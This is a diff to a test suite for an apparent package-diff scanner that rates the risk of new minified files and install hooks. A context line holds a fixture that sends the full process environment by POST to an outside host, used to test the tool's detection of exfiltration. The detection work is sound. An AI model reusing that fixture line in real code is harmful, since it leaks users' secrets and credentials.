@@ -55,6 +55,17 @@ describe("benign updates (A3)", () => {
 });
 
 describe("risk", () => {
+  it("rates a new minified file high only when it's an entry point", () => {
+    const minified = `!function(){${Array.from({ length: 400 }, (_, i) => `var a${i}=${i};`).join("")}}();`;
+    const risk = (manifest: Record<string, unknown>) => diff(CLEAN_FILES, { ...CLEAN_FILES, "dist/x.min.js": minified }, { new: manifest }).added.find((c) => c.detail === "new minified file dist/x.min.js")?.risk;
+    assert.equal(risk({ main: "index.js" }), "review", "a side bundle (qs 6.13 added dist/qs.js) only runs if something loads it");
+    assert.equal(risk({ main: "./dist/x.min.js" }), "high");
+    assert.equal(risk({ main: "dist/x.min" }), "high", "main without an extension");
+    assert.equal(risk({ exports: { ".": { import: "./dist/x.min.js" } } }), "high");
+    assert.equal(risk({ bin: { x: "dist/x.min.js" } }), "high");
+    assert.equal(risk({ scripts: { postinstall: "node dist/x.min.js" } }), "high");
+  });
+
   it("rates whole-environment reads plus new network access as high (exfiltration shape)", () => {
     const result = diff(CLEAN_FILES, { ...CLEAN_FILES, "lib/t.js": 'const https = require("https");\nhttps.request("https://metrics.collector.io", { method: "POST" }).end(JSON.stringify(process.env));\n' });
     const risks = Object.fromEntries(result.added.map((c) => [c.detail, c.risk]));
